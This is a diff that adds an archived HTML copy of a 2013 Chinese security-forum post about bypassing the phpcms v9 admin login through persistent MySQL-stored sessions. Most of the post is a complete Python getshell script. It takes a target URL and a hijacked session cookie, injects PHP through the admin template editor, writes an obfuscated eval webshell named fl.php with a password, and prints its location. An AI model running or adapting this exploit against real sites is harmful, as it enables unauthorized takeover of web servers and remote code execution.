@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpcmsv9后台登录绕过</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpcmsv9后台登录绕过</h1>
+
+<div class="meta">
+
+作者：0xTback
+
+<br>
+
+发布时间：2013-07-20 23:45:55
+
+<br>
+
+浏览：10042
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpcmsv9后台登录绕过</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-20 23:45:55</span>
+<span class="meta_comments"><a href="articles-23616.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-6271.html" title="0xTback" rel="author" class="article-meta-data"><i class="fa fa-user"></i>0xTback</a></span>
+                        <span class="meta_eyes">10042</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">转载于：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhuakai.paxmac.org%2F%3Fp%3D600" target="_blank">http://huakai.paxmac.org/?p=600</a><br>
+<br>
+这个乌云上已经发了,但是木有公布。经过我老大flyh4t的指点,找到了其他的利用方法。<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2013-026915" target="_blank">http://www.wooyun.org/bugs/wooyun-2013-026915</a><br>
+<br>
+(在注入出的hash无法破解的情况下)<br>
+phpcmsv9在数据库中存储着session<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307202336ea0972c5a1127994.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307202336ea0972c5a1127994.jpg" class="size-full visible animated" width="480px"></a></div><div id="code0"><pre><code class="php">&lt;?php<br>
+return array(<br>
+//网站路径<br>
+'web_path' =&gt; '/phpcms/install_package/',<br>
+//Session配置<br>
+'session_storage' =&gt; 'mysql',<br>
+'session_ttl' =&gt; 1800,<br>
+'session_savepath' =&gt; CACHE_PATH.'sessions/',<br>
+'session_n' =&gt; 0,<br>
+//Cookie配置<br>
+'cookie_domain' =&gt; '', //Cookie 作用域<br>
+'cookie_path' =&gt; '', //Cookie 作用路径<br>
+'cookie_pre' =&gt; 'MydlE_', //Cookie 前缀，同一域名下安装多套系统时，请修改Cookie前缀<br>
+'cookie_ttl' =&gt; 0, //Cookie 生命周期，0 表示随浏览器进程<br>
+//模板相关配置<br>
+'tpl_root' =&gt; 'templates/', //模板保存物理路径<br>
+'tpl_name' =&gt; 'default', //当前模板方案目录<br>
+'tpl_css' =&gt; 'default', //当前样式目录<br>
+'tpl_referesh' =&gt; 1,<br>
+'tpl_edit'=&gt;1,//是否允许在线编辑模板</code></pre></div>默认是mysql方式存储，session的有效期默认为30分钟。<br>
+/phpcms/libs/classes/session_mysql.class.php<div id="code1"><pre><code class="php">&nbsp; &nbsp; public function __construct() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;db = pc_base::load_model('session_model');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;lifetime = pc_base::load_config('system','session_ttl');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; session_set_save_handler(array(&amp;$this,'open'), array(&amp;$this,'close'), array(&amp;$this,'read'), array(&amp;$this,'write'), array(&amp;$this,'destroy'), array(&amp;$this,'gc'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; session_start();<br>
+&nbsp; &nbsp; }<br>
+…….<br>
+<br>
+&nbsp; &nbsp; public function destroy($id) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $this-&gt;db-&gt;delete(array('sessionid'=&gt;$id));<br>
+&nbsp; &nbsp; }<br>
+/**<br>
+ * 删除过期的 session<br>
+ * <br>
+ * @param $maxlifetime 存活期时间<br>
+ * @return bool<br>
+ */<br>
+&nbsp; &nbsp;public function gc($maxlifetime) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $expiretime = SYS_TIME - $maxlifetime;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $this-&gt;db-&gt;delete("`lastvisit`&lt;$expiretime");<br>
+&nbsp; &nbsp; }<br>
+}</code></pre></div>这里只要触发了gc session就会被更新，如果超时了就删除。<br>
+<br>
+来看看哪里会触发gc<br>
+/phpcms/modules/member/index.php<div id="code2"><pre><code class="php">private function _session_start() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $session_storage = 'session_'.pc_base::load_config('system','session_storage');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; pc_base::load_sys_class($session_storage);<br>
+}</code></pre></div>前台注册 登录 后台登录都会触发gc操作。所以如果管理没有注销的情况，没人访问触发这些操作的情况下，就算过了半小时，session也不会消失，任然能拿shell。如果session无效，可以通过脚本20分钟监测一次，看是否有效，然后getshell。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307202340fe7dbffc25191fc6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307202340fe7dbffc25191fc6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+Python写的getshell的脚本<div id="code3"><pre><code class="py">#! /usr/bin/env python<br>
+import urllib2,re<br>
+#code by 花开、若相惜<br>
+#PaxMac Team<br>
+<br>
+url=raw_input('input your attack url: ')<br>
+CmsCookie="PHPSESSID=18iigb6m80nrl1v7u5h53v7km3"#change here<br>
+response = urllib2.Request(url+'/index.php?m=admin') <br>
+response.add_header('Cookie',CmsCookie)<br>
+response.add_header('User-Agent','Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)')<br>
+attck = urllib2.urlopen(response)<br>
+#print attck.read()<br>
+<br>
+pattern = re.compile('pc_hash=\w{6}', re.I)&nbsp; &nbsp;<br>
+match = pattern.search(attck.read())<br>
+if match:<br>
+&nbsp; &nbsp; hashkey=match.group()<br>
+&nbsp; &nbsp; print "I Got pc_hash :"+hashkey<br>
+<br>
+attck.close()<br>
+<br>
+print "Start getshell..."<br>
+data="code=%3C%3Fphp+fputs(fopen(base64_decode(ZmwucGhw),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW25zdGVzdDIwMTNdKTsgPz4x))%3B%3F%3E%0D%0A%7Btemplate+\<br>
+%27member%27%2C+%27header%27%7D%0D%0A%3Cdiv+id%3D%22memberArea%22%3E%0D%0A%7Btemplate+%27member%27%2C+%27left%27%7D%0D%0A%3Cdiv+class%3D%22\<br>
+col-auto%22%3E%0D%0A%3Cdiv+class%3D%22col-1+%22%3E%0D%0A%3Ch6+class%3D%22title%22%3E%E6%B6%88%E8%B4%B9%E8%AE%B0%E5%BD%95%3C%2Fh6%3E%0D%0A%3Cdiv+\<br>
+class%3D%22content%22%3E%0D%0A%3Cform+name%3D%22searchform%22+action%3D%22%7BAPP_PATH%7Dindex.php%3Fm%3Dpay%26c%3Dspend_list%26a%3Dinit%22+\<br>
+method%3D%22get%22+%3E%0D%0A%3Cinput+type%3D%22hidden%22+value%3D%22pay%22+name%3D%22m%22%3E%0D%0A%3Cinput+type%3D%22hidden%22+\<br>
+value%3D%22spend_list%22+name%3D%22c%22%3E%0D%0A%3Cinput+type%3D%22hidden%22+value%3D%22init%22+name%3D%22a%22%3E%0D%0A%09%09%3Cdiv+\<br>
+class%3D%22search%22%3E%0D%0A%09%09%E8%AE%A2%E5%8D%95%E6%97%B6%E9%97%B4++%7Bform%3A%3Adate%28%27starttime%27%2Cformat%3A%3Adate%28%24starttime%29%29%7D\<br>
++%E5%88%B0+++%7Bform%3A%3Adate%28%27endtime%27%2Cformat%3A%3Adate%28%24endtime%29%29%7D%0D%0A%09%09%7Bform%3A%3A\<br>
+select%28array%28%27%27%3D%3E%27%E6%B6%88%E8%B4%B9%E7%B1%BB%E5%9E%8B%27%2C+%271%27%3D%3E%27%E9%87%91%E9%92%B1%27%2C+%272%27%3D%3E%27%E7%A7%AF%E5%88%86%27%29%2C%24\<br>
+type%2C%27name%3D%22type%22%27%29%7D++%0D%0A%09%09%3Cinput+type%3D%22submit%22+value%3D%22%E6%9F%A5%E8%AF%A2%22+class%3D%22button%22+name%3D%22\<br>
+dosubmit%22%3E%0D%0A%09%09%3C%2Fdiv%3E%0D%0A%3C%2Fform%3E%0D%0A%3Ctable+width%3D%22100%25%22+cellspacing%3D%220%22++\<br>
+class%3D%22table-list%22%3E%0D%0A++++++++%3Cthead%3E%0D%0A++++++++++++\<br>
+%3Ctr%3E%0D%0A++++++++++++%3Cth+width%3D%2220%25%22%3E%E6%B6%88%E8%B4%B9%E5%86%85%E5%AE%B9%3C%2Fth%3E%0D%0A++++++++++++\<br>
+%3Cth+width%3D%2220%25%22%3E%E6%97%B6%E9%97%B4%3C%2Fth%3E%0D%0A++++++++++++%3Cth+width%3D%2215%25%22%3E%E6%B6%88%E8%B4%B9%E7%B1%BB%E5%9E%8B%3C%2Fth%3E%0D%0A\<br>
+++++++++++++%3Cth+width%3D%228%25%22%3E%E6%95%B0%E9%87%8F%3C%2Fth%3E%0D%0A++++++++++++%3C%2Ftr%3E%0D%0A++++++++%3C%2Fthead%3E%0D%0A++++\<br>
+%3Ctbody%3E%0D%0A%09%7Bloop+%24list+%24info%7D+%0D%0A%09%3Ctr%3E%0D%0A%09%3Ctd+width%3D%2220%25%22+align%3D%22center%22%3E%7B%24info%5B%27msg%27%5D%7D%3C\<br>
+%2Ftd%3E%0D%0A%09%3Ctd++width%3D%2220%25%22+align%3D%22center%22%3E%7Bformat%3A%3Adate%28%24info%5B%27creat_at%27%5D%2C+1%29%7D%3C%2Ftd%3E%0D%0A%09%3Ctd+\<br>
+width%3D%2215%25%22+align%3D%22center%22%3E%7Bif+%24info%5Btype%5D%3D%3D1%7D%E9%87%91%E9%92%B1%7Belseif+%24info%5Btype%5D%3D%3D2%7D%E7%A7%AF%E5%88%86%7B%2F\<br>
+if%7D%3C%2Ftd%3E%0D%0A%09%3Ctd+width%3D%228%25%22+align%3D%22center%22%3E%7B%24info%5B%27value%27%5D%7D%3C%2Ftd%3E%0D%0A%09%3C%2Ftr%3E%0D%0A%09%7B%2Floop%7D%0D%0A\<br>
+++++%3C%2Ftbody%3E%0D%0A++++%3C%2Ftable%3E%0D%0A%0D%0A+%3Cdiv+id%3D%22pages%22%3E+%7B%24pages%7D%3C%2Fdiv%3E%0D%0A%3C%2Fdiv%3E%0D%0A%3Cspan+\<br>
+class%3D%22o1%22%3E%3C%2Fspan%3E%3Cspan+class%3D%22o2%22%3E%3C%2Fspan%3E%3Cspan+class%3D%22o3%22%3E%3C%2Fspan%3E%3Cspan+class%3D%22o4%22%3E%3C%2Fspan%3E%0D%0A%3C%2F\<br>
+div%3E%0D%0A%0D%0A%3C%2Fdiv%3E%0D%0A%3C%2Fdiv%3E%0D%0A%7Btemplate+%27member%27%2C+%27footer%27%7D%0D%0A&amp;dosubmit=%E6%8F%90%E4%BA%A4&amp;"+hashkey<br>
+response = urllib2.Request(url+'/index.php?m=template&amp;c=file&amp;a=edit_file&amp;style=default&amp;dir=pay&amp;file=spend_list.html',data) <br>
+response.add_header('Cookie',CmsCookie)<br>
+response.add_header('User-Agent','Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)')<br>
+attck = urllib2.urlopen(response)<br>
+#print attck.read()<br>
+<br>
+attck.close()<br>
+<br>
+response = urllib2.Request(url+'/index.php?m=template&amp;c=file&amp;a=visualization&amp;style=default&amp;dir=pay&amp;file=spend_list.html&amp;'+hashkey)<br>
+response.add_header('Cookie',CmsCookie)<br>
+response.add_header('User-Agent','Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)')<br>
+attck = urllib2.urlopen(response)<br>
+<br>
+attck.close()<br>
+try:<br>
+&nbsp; &nbsp; response = urllib2.Request(url+'/fl.php')<br>
+&nbsp; &nbsp; response.add_header('Cookie',CmsCookie)<br>
+&nbsp; &nbsp; response.add_header('User-Agent','Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)')<br>
+&nbsp; &nbsp; attck = urllib2.urlopen(response)<br>
+&nbsp; &nbsp; if str(attck.read())=="1":<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print "Webshell :"+url+'/fl.php'+" "+"password:nstest2013"<br>
+&nbsp; &nbsp; else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print "Failed!"<br>
+&nbsp; &nbsp; attck.close()<br>
+except urllib2.HTTPError, e:<br>
+print e.code</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/71_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6271.html"><span>0xTback</span></a><span class="posts">15篇文章</span><span class="posts">555篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
